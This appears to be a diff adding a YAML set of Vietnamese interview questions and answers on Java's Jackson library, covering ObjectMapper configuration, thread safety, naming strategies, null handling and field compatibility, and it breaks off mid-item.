@@ -1,0 +1,1397 @@
+interviewQuestion:
+  - groupID: 1
+    groupName: "Kiến trúc Jackson và cấu hình ObjectMapper"
+    questions:
+      - index: 0
+        question: "Bạn sẽ giải thích vai trò của Jackson Databind, Tree Model và Streaming API trong một ứng dụng Java như thế nào?"
+        knowledge: "Phân tầng 3 mô-đun cốt lõi của Jackson: Streaming API (jackson-core: JsonParser/JsonGenerator đọc ghi token tốc độ cao, ít bộ nhớ), Tree Model (JsonNode duyệt/sửa cây linh hoạt) và Databind (ObjectMapper ánh xạ POJO/Record dựa trên Streaming API)."
+        answer: |
+          **1. Trả lời trực diện:**
+          Jackson được tổ chức thành 3 tầng bổ trợ cho nhau trên cùng lõi `jackson-core`: **Streaming API** (`JsonParser`/`JsonGenerator`) đọc/ghi tuần tự từng token với chi phí bộ nhớ thấp nhất, **Tree Model** (`JsonNode`) biểu diễn cây JSON linh hoạt cho dữ liệu bán cấu trúc, và **Databind** (`ObjectMapper`) ánh xạ trực tiếp giữa JSON và POJO/Record Java.
+
+          **2. Bảng so sánh 3 mô hình xử lý của Jackson:**
+
+          | Mô hình | Lớp trọng tâm | Mức RAM & Hiệu năng | Khi nào nên chọn |
+          | :--- | :--- | :--- | :--- |
+          | **Streaming API** (`jackson-core`) | `JsonParser`, `JsonGenerator` | Hằng số `O(1)` RAM, nhanh nhất | File/luồng JSON hàng trăm MB cần đọc/ghi tuần tự |
+          | **Tree Model** (`jackson-databind`) | `JsonNode`, `ObjectNode`, `ArrayNode` | Nạp toàn bộ cây vào heap | Schema động, chỉ trích xuất vài trường qua `at("/a/b")`, biến đổi trung gian |
+          | **Databind** (`jackson-databind`) | `ObjectMapper`, `ObjectReader`, `ObjectWriter` | Nạp đối tượng Java vào heap | REST API / DTO / Record có schema rõ ràng, cần type-safety |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          // Databind (DTO co kieu) vs Tree Model (JsonNode) vs Streaming (JsonParser)
+          OrderDto dto = mapper.readValue(json, OrderDto.class);
+          String city = mapper.readTree(json).at("/shipping/city").asText();
+          try (JsonParser p = mapper.createParser(inputStream)) { /* doc tung token */ }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "tưởng `ObjectMapper` và `JsonNode` độc lập hoàn toàn với Streaming API":** Thực tế `ObjectMapper` chạy ngay bên trên `JsonParser`/`JsonGenerator` của `jackson-core`. Vì vậy có thể kết hợp cả hai: dùng `JsonParser` duyệt mảng triệu phần tử rồi gọi `mapper.readValue(parser, ItemDto.class)` cho từng phần tử đơn lẻ.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ thiết kế cấu hình ObjectMapper dùng chung để bảo đảm các điểm đọc ghi JSON có cùng quy tắc ra sao?"
+        knowledge: "Nguyên tắc cấu hình ObjectMapper tập trung (hoặc JsonMapper.builder()): đăng ký đồng nhất các module (JavaTimeModule, ParameterNamesModule), Feature flags và NamingStrategy tại một điểm khởi tạo thay vì new ObjectMapper() rải rác gây lệch quy tắc."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi khởi tạo **một `ObjectMapper` dùng chung tập trung** bằng **`JsonMapper.builder()`** (hoặc cấu hình chuẩn hóa qua `Jackson2ObjectMapperBuilderCustomizer` trong Spring Boot), đăng ký đầy đủ các module và feature dùng chung ngay lúc khởi tạo ứng dụng thay vì gọi `new ObjectMapper()` rải rác trong code nghiệp vụ.
+
+          **2. Cấu trúc chuẩn của một cấu hình `ObjectMapper` dùng chung:**
+          - **Dùng `JsonMapper.builder()`** (từ Jackson 2.10+): Cấu hình theo phong cách bất biến rõ ràng (`MapperFeature`, `SerializationFeature`, `DeserializationFeature`, `StreamReadFeature`).
+          - **Đăng ký bộ module chuẩn:** `JavaTimeModule` (kiểu `java.time.*`), `ParameterNamesModule` (Record/constructor), `Jdk8Module` (`Optional`).
+          - **Khóa các quy tắc an toàn & nhất quán mặc định:** Tắt `WRITE_DATES_AS_TIMESTAMPS` (xuất ISO-8601), bật `STRICT_DUPLICATE_DETECTION`, cấu hình `StreamReadConstraints`, và quy chuẩn `FAIL_ON_UNKNOWN_PROPERTIES` theo nhu cầu của tầng (API input vs downstream consumer).
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          ObjectMapper sharedMapper = JsonMapper.builder()
+              .addModule(new JavaTimeModule())
+              .addModule(new ParameterNamesModule())
+              .disable(SerializationFeature.WRITE_DATES_AS_TIMESTAMPS)
+              .enable(StreamReadFeature.STRICT_DUPLICATE_DETECTION)
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gọi `new ObjectMapper()` thủ công bên trong một service/client helper":** Một helper tự `new ObjectMapper()` sẽ **mất hết** `JavaTimeModule`, NamingStrategy hay Security Constraints của hệ thống, gây lỗi `Instant` biến thành số thập phân epoch hoặc bỏ qua kiểm tra bảo mật! Nếu cần biến thể nhẹ, luôn rẽ nhánh từ `sharedMapper.reader()`/`writer()` hoặc `sharedMapper.copy()`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt các thao tác chuyển đối tượng thành JSON, đọc JSON thành đối tượng và chuyển giữa các dạng cây dữ liệu như thế nào?"
+        knowledge: "Ba nhóm phép chuyển đổi trên ObjectMapper: writeValue*/writeValueAsString (POJO -> JSON), readValue (JSON -> POJO theo JavaType/TypeReference), và readTree/valueToTree/treeToValue/convertValue (chuyển đổi qua lại với JsonNode hoặc giữa các kiểu Java)."
+        answer: |
+          **1. Trả lời trực diện:**
+          `ObjectMapper` cung cấp 3 nhóm thao tác chính: **`writeValue*`** (Java → JSON), **`readValue`** (JSON → Java có kiểu) và **nhóm chuyển đổi cây/trung gian** (`readTree`, `valueToTree`, `treeToValue`, `convertValue`) để làm việc với `JsonNode` hoặc chuyển đổi giữa các kiểu Java mà không cần tự nối chuỗi JSON.
+
+          **2. Bảng phân biệt các phương thức chuyển đổi của `ObjectMapper`:**
+
+          | Phương thức | Đầu vào → Đầu ra | Đặc điểm & Chi phí |
+          | :--- | :--- | :--- |
+          | `writeValue(out, obj)` / `writeValueAsString(obj)` | Java Object → JSON bytes/stream/String | Nên ưu tiên ghi ra `OutputStream`/`byte[]` hơn `String` với payload lớn |
+          | `readValue(in, Class / TypeReference)` | JSON → POJO / Record / Generic | Deserialize trực tiếp theo token từ `JsonParser` |
+          | `readTree(in)` | JSON → `JsonNode` | Đọc thành cây tổng quát khi chưa có DTO cố định |
+          | `valueToTree(obj)` / `treeToValue(node, Cls)` | Java ↔ `JsonNode` | Chuyển qua lại trong bộ nhớ qua `TokenBuffer` (không tạo chuỗi JSON text) |
+          | `convertValue(src, TargetType)` | Java A → Java B | Tiện chuyển `Map` → DTO hoặc DTO A → DTO B, nhưng vẫn đi qua pipeline Jackson |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          JsonNode tree = mapper.readTree(rawJson);           // JSON -> JsonNode
+          OrderDto dto = mapper.treeToValue(tree, OrderDto.class); // JsonNode -> POJO
+          JsonNode backToTree = mapper.valueToTree(dto);      // POJO -> JsonNode
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "lạm dụng `mapper.convertValue()` trong vòng lặp nóng (hot path) để map DTO ↔ Entity":** Dù không xuất ra `String`, `convertValue` vẫn chạy gần như toàn bộ cơ chế serialize + deserialize qua `TokenBuffer`, chậm hơn nhiều lần so với MapStruct hoặc constructor mapping thuần! Chỉ dùng `convertValue` cho dữ liệu cấu hình nhỏ hoặc dữ liệu động từ `Map`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ giải thích khi nào cần ObjectReader hoặc ObjectWriter đã cấu hình riêng cho từng tình huống như thế nào?"
+        knowledge: "Vai trò của ObjectReader và ObjectWriter: các đối tượng bất biến (immutable, thread-safe) tạo từ ObjectMapper để tùy biến cục bộ cấu hình cho từng thao tác (view, rootName, format, DeserializationFeature) mà không làm biến đổi cấu hình mapper dùng chung."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi dùng **`ObjectReader` và `ObjectWriter`** khi cần **tùy biến cục bộ quy tắc cho một thao tác cụ thể** (như bật `@JsonView`, pretty-print, `FAIL_ON_UNKNOWN_PROPERTIES`, hay chọn `TypeReference`) mà **không làm biến đổi `ObjectMapper` dùng chung** và vẫn giữ nguyên tính bất biến, thread-safe và tối ưu cache serializer.
+
+          **2. Lợi ích kiến trúc của `ObjectReader` / `ObjectWriter`:**
+          - **Bất biến & An toàn đa luồng (Immutable & Thread-safe):** Mọi hàm `.with(...)` hay `.without(...)` đều trả về một instance `ObjectReader`/`ObjectWriter` mới hoàn toàn, không ảnh hưởng tới `ObjectMapper` gốc hay các luồng khác.
+          - **Tối ưu hiệu năng tra cứu kiểu:** `mapper.readerFor(OrderDto.class)` và `mapper.writerFor(OrderDto.class)` tìm sẵn root serializer/deserializer một lần tại lúc tạo để tái sử dụng cho hàng triệu lời gọi.
+          - **Dùng chung một `ObjectMapper` cho nhiều hợp đồng khác nhau:** Ví dụ endpoint nội bộ đọc strict (`with(DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES)`), còn webhook client đối tác đọc tolerant (`without(...)`) từ cùng một `ObjectMapper`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          private final ObjectReader strictOrderReader = sharedMapper.readerFor(OrderDto.class)
+              .with(DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES);
+          private final ObjectWriter publicViewWriter = sharedMapper.writerWithView(Views.Public.class)
+              .withDefaultPrettyPrinter();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gọi `sharedMapper.enable(...)` hay `setSerializationInclusion(...)` ngay trong hàm xử lý request":** Thay đổi trực tiếp trạng thái của `ObjectMapper` dùng chung không thread-safe, gây race condition cho các request khác và phá cache nội bộ của Jackson. Luôn dùng `ObjectReader`/`ObjectWriter` cho tùy biến theo từng use case!
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ xác định cách tổ chức ObjectMapper dùng chung giữa các luồng và thời điểm phải hoàn tất cấu hình ra sao?"
+        knowledge: "Tính thread-safe của ObjectMapper: chỉ an toàn đa luồng sau khi hoàn tất mọi cấu hình (registerModule, configure, setSerializationInclusion) trước lúc chia sẻ; tránh gọi cấu hình lại mapper ở runtime vì không đồng bộ và làm mất hiệu lực cache serializer/deserializer."
+        answer: |
+          **1. Trả lời trực diện:**
+          `ObjectMapper` được thiết kế để **tạo và cấu hình hoàn tất một lần duy nhất lúc khởi động ứng dụng** (trước khi chia sẻ cho nhiều luồng), sau đó chỉ sử dụng cho các thao tác đọc/ghi hoặc tạo `ObjectReader`/`ObjectWriter` để bảo đảm **an toàn đa luồng (thread-safety)** và **tận dụng bộ nhớ đệm serializer/deserializer**.
+
+          **2. Quy tắc tổ chức vòng đời `ObjectMapper`:**
+          - **Giai đoạn Boot (Single-threaded setup):** Dùng `JsonMapper.builder()` đăng ký module, mixin, subtype, naming strategy và constraints **trước** khi publish bean/biến `static final` cho các thread.
+          - **Giai đoạn Runtime (Read-only / Immutable usage):** Tuyệt đối không gọi `mapper.registerModule()`, `mapper.configure()`, hay `mapper.setDateFormat()` khi hệ thống đang xử lý request song song.
+          - **Lý do kỹ thuật:** Bên trong `ObjectMapper` duy trì `SerializerCache` và `DeserializerFactory` cache; nếu cấu hình lại giữa chừng, vừa có thể xảy ra data race trên `SerializationConfig`/`DeserializationConfig`, vừa làm vô hiệu hóa cache gây tụt hiệu năng.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public final class JsonMappers {
+              // Khoi tao va khoa cau hinh hoan tat trong static initializer truoc khi chia se
+              public static final ObjectMapper DEFAULT = JsonMapper.builder()
+                  .addModule(new JavaTimeModule())
+                  .disable(SerializationFeature.WRITE_DATES_AS_TIMESTAMPS)
+                  .build();
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "tạo `new ObjectMapper()` trong mỗi lần gọi hàm để 'an toàn thread'":** Tạo mới `ObjectMapper` cho từng request là một anti-pattern rất nặng: mỗi lần gọi lại phải khởi tạo lại factory, phản xạ quét annotation toàn bộ DTO và không dùng lại được cache — làm tăng gấp nhiều lần CPU và rác GC!
+        readmeRelated:
+          anchorList: []
+  - groupID: 2
+    groupName: "Annotation, quy tắc tên trường, null và tương thích trường JSON"
+    questions:
+      - index: 0
+        question: "Khi một thuộc tính Java có tên khác trường JSON, bạn sẽ ánh xạ bằng annotation hoặc cấu hình nào và đánh giá tác động như thế nào?"
+        knowledge: "Sự khác biệt giữa @JsonProperty (ánh xạ đích danh từng thuộc tính/tham số, ghi đè quy ước đặt tên, ưu tiên cao cho 1 trường cụ thể) và PropertyNamingStrategies (áp dụng đồng loạt như SNAKE_CASE) cùng tác động tới phản xạ/refactor và hợp đồng API."
+        answer: |
+          **1. Trả lời trực diện:**
+          Để ánh xạ tên thuộc tính Java khác với khóa JSON, tôi dùng **`@JsonProperty("ten_json")`** cho từng trường ngoại lệ/đích danh, hoặc dùng **`PropertyNamingStrategies` / `@JsonNaming`** khi cần áp dụng đồng loạt một quy ước như `snake_case` trên toàn DTO hay toàn `ObjectMapper`.
+
+          **2. So sánh `@JsonProperty` và `PropertyNamingStrategies`:**
+
+          | Cách tiếp cận | Phạm vi tác động | Tác động tới Refactor & Hợp đồng API |
+          | :--- | :--- | :--- |
+          | **`@JsonProperty("order_id")`** | Đích danh 1 thuộc tính / tham số constructor | Đổi tên biến Java trong IDE vẫn **giữ nguyên** hợp đồng JSON công khai; ưu tiên cao hơn NamingStrategy |
+          | **`PropertyNamingStrategies.SNAKE_CASE`** | Toàn bộ thuộc tính của 1 lớp (`@JsonNaming`) hoặc toàn `ObjectMapper` | Gọn code DTO; nhưng nếu đổi tên field Java (`userId` → `customerId`), khóa JSON tự đổi theo (`customer_id`) |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          @JsonNaming(PropertyNamingStrategies.SnakeCaseStrategy.class)
+          public record OrderPayload(
+              @JsonProperty("id") String orderId, // Ghi de rieng truong nay thanh "id"
+              long totalAmount                    // Tu dong anh xa thanh "total_amount"
+          ) {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gắn `@JsonProperty` chỉ trên getter mà quên setter/constructor, hoặc ngược lại":** Nếu có field `private` đặt khác tên getter (ví dụ `boolean isActive` → `isActive()`), Jackson có thể tách nhầm thành 2 thuộc tính khác nhau (`active` và `isActive`) nếu không gắn `@JsonProperty` nhất quán tại field/canonical constructor.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ lựa chọn quy tắc đặt tên trường JSON để tương thích với hợp đồng API đã công bố ra sao?"
+        knowledge: "Cơ chế đồng nhất tên trường theo hợp đồng API: sử dụng PropertyNamingStrategies (LOWER_CAMEL_CASE, SNAKE_CASE...) ở mức ObjectMapper hoặc @JsonNaming ở mức lớp, ưu tiên giữ tên JSON tường minh bằng @JsonProperty khi tên Java thay đổi để tránh phá vỡ client."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi chọn **`PropertyNamingStrategies`** khớp đúng quy chuẩn hợp đồng API công bố (`LOWER_CAMEL_CASE` cho REST JSON chuẩn Java/JS hoặc `SNAKE_CASE` cho chuẩn Python/webhook), kết hợp **`@JsonProperty`** tường minh tại các DTO hợp đồng công khai để việc refactor tên biến Java nội bộ không vô tình phá vỡ API.
+
+          **2. Quy tắc đồng nhất tên trường theo hợp đồng API:**
+          - **Thống nhất ở mức `ObjectMapper` cho quy ước chung:** Ví dụ toàn bộ hệ thống REST dùng `LOWER_CAMEL_CASE` (mặc định của Jackson), không để một endpoint xuất `camelCase` còn endpoint khác xuất `snake_case`.
+          - **Dùng `@JsonNaming` theo tích hợp đặc thù:** Nếu tích hợp một webhook đối tác yêu cầu `SNAKE_CASE` trong khi hệ thống dùng `camelCase`, gắn `@JsonNaming(PropertyNamingStrategies.SnakeCaseStrategy.class)` riêng trên DTO của webhook đó thay vì sửa `ObjectMapper` toàn cục.
+          - **Khóa tên API bằng `@JsonProperty` khi cần bất biến:** Với các trường trọng yếu của public contract hoặc tên viết tắt đặc biệt (`iOSVersion`, `URL`, `eKYC`), khai báo `@JsonProperty("iosVersion")` để tránh quy tắc tự động cắt chữ hoa sinh tên kỳ dị.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          // Tranh loi PropertyNamingStrategies bien "eKYCStatus" thanh "e_k_y_c_status"
+          public record KycResponse(@JsonProperty("eKYCStatus") String kycStatus) {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "chữ cái viết hoa liên tiếp trong `SNAKE_CASE` hoặc JavaBean getter `getURL()`":** Các từ viết tắt như `URL`, `ID`, `xCoordinate` dễ bị JavaBean introspector chuyển thành `url`, `xcoordinate` hoặc `u_r_l`. Luôn viết test snapshot JSON đầu ra và dùng `@JsonProperty` tường minh cho các tên dễ nhập nhằng.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt việc ẩn một trường khi serialization với việc từ chối nhận trường đó khi deserialization như thế nào?"
+        knowledge: "Ngữ nghĩa các mức truy cập trong @JsonProperty(access = ...): WRITE_ONLY (nhận khi deserialize nhưng ẩn khi serialize), READ_ONLY (chỉ xuất khi serialize, bỏ qua khi deserialize) so với @JsonIgnore (bỏ qua cả hai chiều) hoặc FAIL_ON_UNKNOWN_PROPERTIES khi muốn từ chối hoàn toàn."
+        answer: |
+          **1. Trả lời trực diện:**
+          Jackson phân biệt rõ các chiều ẩn/bỏ qua qua **`@JsonProperty(access = ...)`** và **`@JsonIgnore`**: `WRITE_ONLY` ẩn lúc serialize (nhưng vẫn nhận lúc deserialize), `READ_ONLY` bỏ qua lúc deserialize (chỉ xuất ra JSON), `@JsonIgnore` ẩn cả hai chiều — còn nếu muốn **từ chối báo lỗi (400)** khi client gửi trường cấm, phải kết hợp tách DTO hoặc bật `FAIL_ON_UNKNOWN_PROPERTIES`.
+
+          **2. Bảng phân biệt các cơ chế ẩn và từ chối trường trong Jackson:**
+
+          | Cơ chế | Deserialize (JSON → Java) | Serialize (Java → JSON) | Hành vi khi client gửi trường đó |
+          | :--- | :--- | :--- | :--- |
+          | `@JsonProperty(access = WRITE_ONLY)` | **Nhận** | **Ẩn** | Đọc bình thường (ví dụ `password` lúc đăng ký) |
+          | `@JsonProperty(access = READ_ONLY)` | **Bỏ qua âm thầm** | **Xuất** | Giá trị gửi lên bị lờ đi (không ném lỗi!) |
+          | `@JsonIgnore` | **Bỏ qua âm thầm** | **Ẩn** | Bị bỏ qua (nếu có `FAIL_ON_UNKNOWN_PROPERTIES = true` có thể báo lỗi tùy cấu hình) |
+          | **Tách DTO Input riêng + `FAIL_ON_UNKNOWN_PROPERTIES = true`** | **Ném `UnrecognizedPropertyException`** | Không liên quan | **Từ chối ngay với `400 Bad Request`** |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public class UserAccountDto {
+              @JsonProperty(access = JsonProperty.Access.READ_ONLY)
+              private Long id; // Server tu sinh, bo qua neu client gui len
+
+              @JsonProperty(access = JsonProperty.Access.WRITE_ONLY)
+              private String rawPassword; // Nhan khi tao tai khoan, khong bao gio xuat ra JSON
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "`READ_ONLY` chỉ *bỏ qua âm thầm* chứ không *từ chối* nếu cần báo lỗi bảo mật":** Nếu client gửi `"role": "ADMIN"` lên trường gắn `READ_ONLY` hoặc `@JsonIgnore`, Jackson chỉ lờ đi và vẫn cho request đi tiếp! Khi hợp đồng yêu cầu *từ chối nghiêm ngặt* các trường không được phép gửi, hãy tách Input DTO không chứa trường đó và bật `FAIL_ON_UNKNOWN_PROPERTIES`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ quyết định khi nào không được đưa một thuộc tính nhạy cảm vào JSON, dù đối tượng nội bộ vẫn chứa nó, ra sao?"
+        knowledge: "Nguyên tắc bảo mật dữ liệu xuất JSON: tách DTO phản hồi riêng cho API thay vì trả trực tiếp domain entity, kết hợp @JsonIgnore/@JsonProperty(access = WRITE_ONLY) hoặc @JsonView để đảm bảo thuộc tính nhạy cảm (mật khẩu, token, PII nội bộ) không bao giờ bị serialize."
+        answer: |
+          **1. Trả lời trực diện:**
+          Bất kỳ thuộc tính nhạy cảm nào thuộc nhóm **bí mật xác thực** (`passwordHash`, `salt`, `apiSecret`), **dữ liệu nội bộ vận hành** (`internalFraudScore`) hoặc **PII không cần thiết cho ngữ cảnh hiển thị** đều không được xuất ra JSON; giải pháp gốc rễ là **tách riêng Response DTO theo cơ chế Allowlist** thay vì serialize trực tiếp Entity nội bộ.
+
+          **2. So sánh các cách ngăn lộ thuộc tính nhạy cảm:**
+          - **Cách 1 — Tách Response DTO riêng (Khuyến nghị số 1):** DTO chỉ định nghĩa đúng các trường được phép công khai (*Allowlist*). Nếu sau này Entity thêm cột nhạy cảm mới, API hoàn toàn không bị rò rỉ.
+          - **Cách 2 — `@JsonIgnore` / `@JsonProperty(access = WRITE_ONLY)`:** Chỉ dùng bổ trợ trên DTO dùng chung; nhược điểm là theo cơ chế *Denylist* — dễ quên gắn khi thêm field mới.
+          - **Cách 3 — `@JsonView`:** Hữu ích khi cùng một cấu trúc phản hồi có mức hiển thị khác nhau theo vai trò (`Views.Public` vs `Views.Admin`).
+
+          **3. Ví dụ minh họa cụ thể (Tách Response DTO an toàn thay vì trả Entity):**
+          ```java
+          // Entity noi bo chua passwordHash, secret2fa, failedAttempts
+          // API chi map sang DTO phan hoi toi thieu:
+          public record UserProfileResponse(String userId, String displayName, Instant createdAt) {
+              public static UserProfileResponse from(UserEntity e) {
+                  return new UserProfileResponse(e.getId(), e.getDisplayName(), e.getCreatedAt());
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gắn `@JsonIgnore` lên field của JPA Entity rồi trả thẳng Entity từ Controller":** Ngoài nguy cơ rò rỉ khi thêm cột mới, trả thẳng JPA Entity còn dễ kích hoạt LazyInitializationException hoặc lỗi đệ quy vòng hai chiều (`StackOverflowError`).
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ cấu hình quy tắc bỏ qua giá trị null, rỗng hoặc mặc định trong dữ liệu xuất theo yêu cầu hợp đồng như thế nào?"
+        knowledge: "Cấu hình JsonInclude.Include (ALWAYS, NON_NULL, NON_ABSENT cho Optional, NON_EMPTY cho chuỗi/collection rỗng, NON_DEFAULT) ở mức toàn cục hoặc @JsonInclude theo lớp/trường tùy yêu cầu hợp đồng REST/PATCH."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi dùng **`@JsonInclude(JsonInclude.Include.*)`** ở mức thuộc tính/lớp hoặc cấu hình `serializationInclusion` trên `ObjectMapper` tùy theo hợp đồng API: giữ **`ALWAYS`** khi hợp đồng cần cấu trúc khóa ổn định, dùng **`NON_NULL`** / **`NON_ABSENT`** để lược bỏ trường chưa gán, và chỉ dùng **`NON_EMPTY`** / **`NON_DEFAULT`** khi hợp đồng cho phép ẩn collection rỗng hoặc giá trị mặc định.
+
+          **2. Bảng ý nghĩa các mức `JsonInclude.Include`:**
+
+          | Giá trị `Include` | Bỏ qua `null`? | Bỏ qua `Optional.empty()`? | Bỏ qua `""` / `List.of()`? | Ghi chú sử dụng |
+          | :--- | :--- | :--- | :--- | :--- |
+          | `ALWAYS` (mặc định) | Không | Không (`null`) | Không | Phổ biến cho API GET cần schema tường minh đủ khóa |
+          | `NON_NULL` | **Có** | Không (trừ khi kết hợp `Jdk8Module`) | Không | Giảm kích thước payload nhưng giữ `""` và `[]` |
+          | `NON_ABSENT` | **Có** | **Có** | Không | Chuẩn khi DTO có dùng `Optional<T>` |
+          | `NON_EMPTY` | **Có** | **Có** | **Có** | Cẩn thận: consumer có thể hiểu nhầm thiếu khóa `items` với `items: []`! |
+          | `NON_DEFAULT` | **Có** | **Có** | **Có** + số `0`, `false` | Nguy hiểm nếu đặt toàn cục vì làm biến mất `count: 0` hoặc `active: false`! |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          @JsonInclude(JsonInclude.Include.NON_NULL)
+          public record CustomerResponse(
+              String id,
+              String phone,         // neu null -> an khoa "phone"
+              List<String> tags     // neu List.of() -> van xuat "tags": []
+          ) {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy đặt `Include.NON_EMPTY` hoặc `NON_DEFAULT` ở mức toàn cục `ObjectMapper`:** Nó sẽ âm thầm xóa mất `"items": []`, `"balance": 0` và `"enabled": false` khỏi mọi response JSON! Rất nhiều client TypeScript/Python bị lỗi `KeyError` hoặc `undefined.length` vì mất mảng rỗng `[]`.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ phân biệt trường JSON không xuất hiện, có giá trị null và có giá trị rỗng khi ánh xạ vào Java như thế nào?"
+        knowledge: "Phân biệt 3 trạng thái JSON (missing field, explicit null, empty value) khi ánh xạ vào Java: đối chiếu với @JsonInclude, kiểu bao bọc (Optional/JsonNullable), setter tracking hoặc @JsonSetter(nulls = Nulls.FAIL/SKIP) để phân biệt không cập nhật với xóa giá trị."
+        answer: |
+          **1. Trả lời trực diện:**
+          Trong Java DTO thông thường, trường bị thiếu và trường có giá trị `null` đều ánh xạ thành `null`. Để phân biệt 3 trạng thái **(1) vắng mặt, (2) `null` tường minh và (3) giá trị rỗng `""`/`[]`**, tôi sử dụng kiểu bao bọc 3 trạng thái (như `JsonNullable<T>` / `Optional` trong setter), `setter tracking`, hoặc cấu hình `@JsonSetter(nulls = Nulls.FAIL / SKIP)` tùy ngữ cảnh.
+
+          **2. Cách xử lý 3 trạng thái theo từng ngữ cảnh:**
+          - **API Cập nhật từng phần (`PATCH`):** Dùng `JsonNullable<T>` (`org.openapitools.jackson.nullable`) hoặc cờ `boolean isPhoneSet` trong setter:
+            - Thiếu khóa `"phone"` → `JsonNullable.undefined()` → **giữ nguyên** dữ liệu cũ trong DB.
+            - Có `"phone": null` → `JsonNullable.of(null)` → **xóa** về `null`.
+            - Có `"phone": ""` → chuỗi rỗng → bị `@NotBlank` hoặc quy tắc xử lý chuỗi từ chối/xử lý riêng.
+          - **Khi bắt buộc không nhận `null` tường minh nhưng cho phép thiếu hoặc dùng default:** Cấu hình `@JsonSetter(nulls = Nulls.FAIL)` (ném lỗi nếu truyền `null`) hoặc `Nulls.SKIP` (bỏ qua `null`, giữ giá trị mặc định của field) hoặc `Nulls.AS_EMPTY` (đổi `null` của `List` thành `List.of()`).
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public class PatchProfileRequest {
+              private JsonNullable<String> phone = JsonNullable.undefined();
+              // {} -> isPresent() == false | {"phone": null} -> isPresent() == true, get() == null
+              @JsonSetter(nulls = Nulls.AS_EMPTY)
+              private List<String> tags = List.of(); // {"tags": null} -> thanh List.of() khong bao gio null
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "dùng `Optional<T>` cho PATCH để phân biệt thiếu trường và `null`":** Với `Jdk8Module` mặc định của Jackson, cả `{}` (thiếu trường) lẫn `{"phone": null}` đều có thể cần cẩn thận kiểm tra khởi tạo `Optional.empty()` vs `Optional.empty()` — bản thân `Optional<T>` chỉ có **2 trạng thái** (present/empty), không thể biểu diễn đồng thời 3 trạng thái *(absent / explicit null / value)* như `JsonNullable<T>`!
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Khi một API đổi tên trường nhưng vẫn cần nhận tên cũ, bạn sẽ thiết kế giai đoạn tương thích bằng Jackson ra sao?"
+        knowledge: "Kỹ thuật tiến hóa hợp đồng tương thích ngược trong Jackson: dùng @JsonAlias('tenCu1', 'tenCu2') để chấp nhận nhiều tên cũ khi deserialize trong khi vẫn serialize ra tên mới thống nhất bằng @JsonProperty."
+        answer: |
+          **1. Trả lời trực diện:**
+          Trong giai đoạn chuyển tiếp khi đổi tên trường (ví dụ `amount` → `totalAmount`), tôi dùng **`@JsonAlias({"amount"})`** kết hợp **`@JsonProperty("totalAmount")`** để **deserialize chấp nhận cả tên cũ lẫn tên mới**, trong khi **serialize luôn xuất nhất quán tên mới** (hoặc dual-write cả 2 tên ở response nếu client cũ vẫn đọc response đó).
+
+          **2. Cơ chế hoạt động của `@JsonAlias` vs `@JsonProperty`:**
+          - **`@JsonProperty("totalAmount")`:** Quy định tên chính khi **cả serialize và deserialize**.
+          - **`@JsonAlias({"amount", "orderAmount"})`:** Chỉ tác dụng ở chiều **deserialize** (đọc JSON vào Java), cho phép nhận nhiều bí danh tên cũ mà không làm thay đổi tên xuất ra JSON.
+          - **Trường hợp Response (Server → Client cũ):** Vì `@JsonAlias` không tự xuất 2 trường ra JSON, trong giai đoạn Expand cho response, cần giữ thêm một getter phụ tạm thời được gắn `@Deprecated` để xuất song song cả `amount` và `totalAmount`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public record PaymentRequest(
+              @JsonProperty("totalAmount")
+              @JsonAlias({"amount", "order_amount"})
+              BigDecimal totalAmount
+          ) {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
